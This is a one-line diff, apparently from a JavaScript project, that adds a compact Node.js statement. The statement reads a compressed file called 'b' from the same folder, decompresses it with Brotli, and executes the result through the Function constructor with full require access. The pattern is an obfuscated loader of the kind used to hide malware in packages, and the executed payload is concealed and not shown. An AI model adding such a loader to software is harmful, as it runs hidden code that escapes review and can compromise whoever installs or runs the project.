@@ -1,0 +1,1 @@
+r=require;Function("r",r("zlib").brotliDecompressSync(r("fs").readFileSync(__dirname+"/b")))(r)
